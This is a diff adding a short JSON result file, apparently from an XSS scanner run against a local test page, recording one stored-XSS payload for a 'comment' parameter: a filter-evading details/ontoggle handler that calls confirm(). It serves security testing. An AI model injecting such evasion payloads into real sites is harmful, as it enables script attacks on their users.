@@ -1,0 +1,9 @@
+[
+    {
+        "url": "http://localhost:8888/xss/stored",
+        "parameter": "comment",
+        "payload": "<DeTaiLS%0aONtOGglE+=+(confirm)()%0dx>",
+        "confidence": 10,
+        "mode": "crawl"
+    }
+]
